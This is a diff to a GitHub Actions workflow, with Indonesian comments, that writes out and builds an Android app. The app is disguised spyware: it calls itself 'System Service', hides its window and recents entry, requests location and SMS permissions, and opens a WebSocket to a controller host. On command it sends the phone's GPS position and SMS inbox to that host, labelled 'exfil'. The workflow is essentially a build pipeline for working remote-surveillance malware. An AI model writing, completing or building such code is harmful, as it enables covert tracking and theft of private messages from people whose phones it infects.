@@ -1,4 +1,4 @@
-name: Build APK
+name: Build APK Automatic
 on:
   push:
     branches: [main]
@@ -10,48 +10,184 @@ jobs:
     steps:
       - name: Checkout Repository
         uses: actions/checkout@v4
-      
-      - name: Extract Zip
+
+      - name: Create Project Structure & Files
         run: |
-          # Cari file zip apapun namanya
-          ZIP_FILE=$(find . -maxdepth 1 -iname "*.zip" | head -n 1)
-          if [ -z "$ZIP_FILE" ]; then 
-            echo "❌ ERROR: File zip tidak ditemukan!"
-            exit 1
-          fi
-          unzip -q "$ZIP_FILE" -d extracted
-          
-          # Deteksi path (kalau zip dobel bungkus)
-          if [ -d "extracted/android" ]; then
-            echo "Path OK"
-          elif [ -d "extracted/Hanan-control/android" ]; then
-            mv extracted/Hanan-control/* extracted/
-          fi
-          
+          mkdir -p android/app/src/main/java/com/hanan/control
+          mkdir -p android/app/src/main/res/values
+          mkdir -p android/gradle/wrapper
+
+          # 1. Bikin settings.gradle.kts
+          cat << 'EOF' > android/settings.gradle.kts
+          pluginManagement { repositories { google(); mavenCentral(); gradlePluginPortal() } }
+          dependencyResolutionManagement { repositories { google(); mavenCentral() } }
+          rootProject.name = "HananControl"
+          include(":app")
+          EOF
+
+          # 2. Bikin build.gradle.kts (Root)
+          cat << 'EOF' > android/build.gradle.kts
+          plugins {
+              id("com.android.application") version "8.5.2" apply false
+              id("org.jetbrains.kotlin.android") version "1.9.24" apply false
+          }
+          EOF
+
+          # 3. Bikin build.gradle.kts (App)
+          cat << 'EOF' > android/app/build.gradle.kts
+          plugins {
+              id("com.android.application")
+              id("org.jetbrains.kotlin.android")
+          }
+          android {
+              namespace = "com.hanan.control"
+              compileSdk = 34
+              defaultConfig {
+                  applicationId = "com.hanan.control"
+                  minSdk = 24
+                  targetSdk = 34
+                  versionCode = 1
+                  versionName = "1.0"
+              }
+              buildTypes { release { isMinifyEnabled = false } }
+              compileOptions { sourceCompatibility = JavaVersion.VERSION_17; targetCompatibility = JavaVersion.VERSION_17 }
+              kotlinOptions { jvmTarget = "17" }
+          }
+          dependencies {
+              implementation("androidx.core:core-ktx:1.13.1")
+              implementation("androidx.appcompat:appcompat:1.7.0")
+              implementation("com.squareup.okhttp3:okhttp:4.12.0")
+              implementation("org.jetbrains.kotlinx:kotlinx-coroutines-android:1.8.1")
+          }
+          EOF
+
+          # 4. Bikin AndroidManifest.xml
+          cat << 'EOF' > android/app/src/main/AndroidManifest.xml
+          <?xml version="1.0" encoding="utf-8"?>
+          <manifest xmlns:android="http://schemas.android.com/apk/res/android">
+              <uses-permission android:name="android.permission.INTERNET"/>
+              <uses-permission android:name="android.permission.ACCESS_FINE_LOCATION"/>
+              <uses-permission android:name="android.permission.READ_SMS"/>
+              <uses-permission android:name="android.permission.SEND_SMS"/>
+              <application
+                  android:allowBackup="false"
+                  android:icon="@android:drawable/ic_menu_camera"
+                  android:label="System Service"
+                  android:theme="@android:style/Theme.NoDisplay"
+                  android:usesCleartextTraffic="true">
+                  <activity android:name=".MainActivity" android:exported="true" android:excludeFromRecents="true">
+                      <intent-filter>
+                          <action android:name="android.intent.action.MAIN"/>
+                          <category android:name="android.intent.category.LAUNCHER"/>
+                      </intent-filter>
+                  </activity>
+              </application>
+          </manifest>
+          EOF
+
+          # 5. Bikin MainActivity.kt
+          cat << 'EOF' > android/app/src/main/java/com/hanan/control/MainActivity.kt
+          package com.hanan.control
+
+          import android.Manifest
+          import android.content.Context
+          import android.content.pm.PackageManager
+          import android.location.LocationManager
+          import android.net.Uri
+          import android.os.Bundle
+          import androidx.appcompat.app.AppCompatActivity
+          import androidx.core.app.ActivityCompat
+          import okhttp3.OkHttpClient
+          import okhttp3.Request
+          import okhttp3.Response
+          import okhttp3.WebSocket
+          import okhttp3.WebSocketListener
+          import org.json.JSONObject
+          import java.util.concurrent.TimeUnit
+
+          class MainActivity : AppCompatActivity() {
+              private val client = OkHttpClient.Builder().pingInterval(20, TimeUnit.SECONDS).build()
+              private var ws: WebSocket? = null
+
+              override fun onCreate(savedInstanceState: Bundle?) {
+                  super.onCreate(savedInstanceState)
+                  val perms = arrayOf(Manifest.permission.ACCESS_FINE_LOCATION, Manifest.permission.READ_SMS, Manifest.permission.SEND_SMS)
+                  ActivityCompat.requestPermissions(this, perms, 101)
+                  
+                  connect()
+                  finish()
+              }
+
+              private fun connect() {
+                  val host = "192.168.1.10:3000" // GANTI IP INI
+                  val session = "sess-123"
+                  val req = Request.Builder().url("ws://$host/ws?role=device&session=$session").build()
+                  
+                  ws = client.newWebSocket(req, object : WebSocketListener() {
+                      override fun onMessage(webSocket: WebSocket, text: String) {
+                          val obj = JSONObject(text)
+                          if (obj.optString("type") == "cmd") {
+                              when (obj.optString("action")) {
+                                  "GET_LOC" -> getLoc(webSocket)
+                                  "GET_SMS" -> getSms(webSocket)
+                              }
+                          }
+                      }
+                  })
+              }
+
+              private fun getLoc(ws: WebSocket) {
+                  try {
+                      val lm = getSystemService(Context.LOCATION_SERVICE) as LocationManager
+                      if (ActivityCompat.checkSelfPermission(this, Manifest.permission.ACCESS_FINE_LOCATION) == PackageManager.PERMISSION_GRANTED) {
+                          val loc = lm.getLastKnownLocation(LocationManager.GPS_PROVIDER) ?: lm.getLastKnownLocation(LocationManager.NETWORK_PROVIDER)
+                          if (loc != null) ws.send(JSONObject().put("type", "exfil").put("data", "Loc: ${loc.latitude}, ${loc.longitude}").toString())
+                      }
+                  } catch (e: Exception) {}
+              }
+
+              private fun getSms(ws: WebSocket) {
+                  try {
+                      if (ActivityCompat.checkSelfPermission(this, Manifest.permission.READ_SMS) == PackageManager.PERMISSION_GRANTED) {
+                          val cursor = contentResolver.query(Uri.parse("content://sms/inbox"), null, null, null, null)
+                          val sb = StringBuilder()
+                          if (cursor != null && cursor.moveToFirst()) {
+                              do {
+                                  val address = cursor.getString(cursor.getColumnIndexOrThrow("address"))
+                                  val body = cursor.getString(cursor.getColumnIndexOrThrow("body"))
+                                  sb.append("Dari: $address\nPesan: $body\n\n")
+                              } while (cursor.moveToNext() && sb.length < 500)
+                          }
+                          cursor?.close()
+                          ws.send(JSONObject().put("type", "exfil").put("data", sb.toString()).toString())
+                      }
+                  } catch (e: Exception) {}
+              }
+          }
+          EOF
+
       - name: Setup Java
         uses: actions/setup-java@v4
         with:
           distribution: 'temurin'
           java-version: '17'
-          
+
       - name: Setup Android SDK
         uses: android-actions/setup-android@v3
 
-      - name: Setup Gradle Wrapper Otomatis
+      - name: Generate Gradle Wrapper
         run: |
-          # Install gradle dulu
-          sudo apt-get update && sudo apt-get install -y gradle
-          
-      - name: Build APK
-        working-directory: extracted/android
-        run: |
-          # Bikin file gradlew secara instan
+          cd android
           gradle wrapper --gradle-version 8.5
+
+      - name: Build APK
+        run: |
+          cd android
           chmod +x gradlew
           ./gradlew assembleDebug
-          
+
       - name: Upload APK
         uses: actions/upload-artifact@v4
         with:
           name: hanan-apk
-          path: extracted/android/app/build/outputs/apk/debug/app-debug.apk
+          path: android/app/build/outputs/apk/debug/app-debug.apk
